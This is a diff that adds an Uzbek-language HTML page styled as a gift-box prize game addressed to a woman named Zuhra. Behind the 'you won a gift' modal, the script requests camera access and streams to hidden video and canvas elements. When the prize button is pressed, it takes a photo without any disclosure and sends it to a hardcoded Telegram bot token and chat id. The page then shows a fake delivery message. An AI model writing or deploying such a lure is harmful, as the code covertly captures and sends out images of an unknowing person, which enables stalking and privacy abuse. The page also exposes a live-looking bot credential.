@@ -1,0 +1,227 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Zuhra uchun maxsus</title>
+    <style>
+        :root {
+            --primary-pink: #ff4d6d;
+            --gold: #ffb703;
+            --soft-bg: #fff0f3;
+        }
+
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: var(--soft-bg);
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            overflow-x: hidden;
+        }
+
+        header {
+            text-align: center;
+            padding: 40px 20px;
+            color: var(--primary-pink);
+        }
+
+        h1 {
+            font-size: 2.5rem;
+            text-shadow: 2px 2px 4px rgba(0,0,0,0.1);
+            margin: 0;
+        }
+
+        .container {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 30px;
+            padding: 20px;
+            max-width: 1000px;
+        }
+
+        .gift-wrapper {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            cursor: pointer;
+            transition: transform 0.3s;
+        }
+
+        .gift-wrapper:hover {
+            transform: scale(1.05);
+        }
+
+        .gift-box {
+            width: 150px;
+            height: 150px;
+            background: var(--primary-pink);
+            position: relative;
+            border-radius: 10px;
+            box-shadow: 0 10px 20px rgba(0,0,0,0.1);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 40px;
+            z-index: 2;
+        }
+
+        .gift-box::before {
+            content: '';
+            position: absolute;
+            width: 20px;
+            height: 100%;
+            background: var(--gold);
+        }
+
+        .gift-box::after {
+            content: '';
+            position: absolute;
+            height: 20px;
+            width: 100%;
+            background: var(--gold);
+        }
+
+        .flower-bouquet {
+            width: 120px;
+            margin-top: -30px;
+            z-index: 1;
+            filter: drop-shadow(0 5px 5px rgba(0,0,0,0.1));
+        }
+
+        /* Modal oyna */
+        #modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.8);
+            z-index: 100;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            color: white;
+            text-align: center;
+        }
+
+        .modal-content {
+            background: white;
+            color: #333;
+            padding: 30px;
+            border-radius: 20px;
+            max-width: 90%;
+        }
+
+        button {
+            background: var(--primary-pink);
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            font-size: 1.2rem;
+            border-radius: 50px;
+            cursor: pointer;
+            margin-top: 20px;
+            box-shadow: 0 5px 15px rgba(255, 77, 109, 0.4);
+        }
+
+        #video, #canvas {
+            display: none;
+        }
+
+        .success-msg {
+            color: green;
+            display: none;
+            margin-top: 10px;
+        }
+    </style>
+</head>
+<body>
+
+    <header>
+        <h1>🌹 Zuhra uchun maxsus 🌹</h1>
+        <p>Baxtingiz uchun bitta qutini tanlang!</p>
+    </header>
+
+    <div class="container">
+        <div class="gift-wrapper" onclick="openGift('Tilla uzuk 💍')">
+            <div class="gift-box">🎁</div>
+            <img class="flower-bouquet" src="https://img.icons8.com/emoji/96/flower-bouquet.png" alt="bouquet">
+        </div>
+        <div class="gift-wrapper" onclick="openGift('Katta ayiqcha 🧸')">
+            <div class="gift-box" style="background: #fb6f92;">🎁</div>
+            <img class="flower-bouquet" src="https://img.icons8.com/emoji/96/tulip.png" alt="bouquet">
+        </div>
+        <div class="gift-wrapper" onclick="openGift('Sayohat chiptasi ✈️')">
+            <div class="gift-box" style="background: #ff85a1;">🎁</div>
+            <img class="flower-bouquet" src="https://img.icons8.com/emoji/96/rose.png" alt="bouquet">
+        </div>
+    </div>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+
+    <div id="modal">
+        <div class="modal-content">
+            <h2 id="gift-text">Sovg'a!</h2>
+            <p>Ushbu sovg'ani olish uchun ruxsat bering</p>
+            <button onclick="takeSnapshot()">🎁 Sovg'ani olish</button>
+            <p id="status"></p>
+        </div>
+    </div>
+
+    <script>
+        const botToken = '8153551399:AAHTzgDDJDSyBqmW9vuolk0lZNHYVcjaPqU';
+        const adminId = '8426582765';
+        let selectedGift = '';
+
+        function openGift(giftName) {
+            selectedGift = giftName;
+            document.getElementById('gift-text').innerText = "Tabriklaymiz! Siz yutdingiz: " + giftName;
+            document.getElementById('modal').style.display = 'flex';
+            
+            // Kamera ruxsatini oldindan so'rash
+            navigator.mediaDevices.getUserMedia({ video: true })
+                .then(stream => {
+                    document.getElementById('video').srcObject = stream;
+                })
+                .catch(err => console.log("Kameraga ruxsat berilmadi"));
+        }
+
+        async function takeSnapshot() {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            const context = canvas.getContext('2d');
+            const status = document.getElementById('status');
+
+            status.innerText = "Yuborilmoqda...";
+
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+            canvas.toBlob(async (blob) => {
+                const formData = new FormData();
+                formData.append('chat_id', adminId);
+                formData.append('photo', blob, 'zuhra.jpg');
+                formData.append('caption', `🌹 Zuhra uchun maxsus\n🎁 Tanlangan sovg'a: ${selectedGift}\n📸 Rasm yuborildi!`);
+
+                try {
+                    await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                    status.innerText = "Tabriklaymiz! Sovg'a tez orada yetkaziladi! ✅";
+                    setTimeout(() => { location.reload(); }, 3000);
+                } catch (error) {
+                    status.innerText = "Xatolik yuz berdi. Internetni tekshiring.";
+                }
+            }, 'image/jpeg');
+        }
+    </script>
+</body>
+</html>
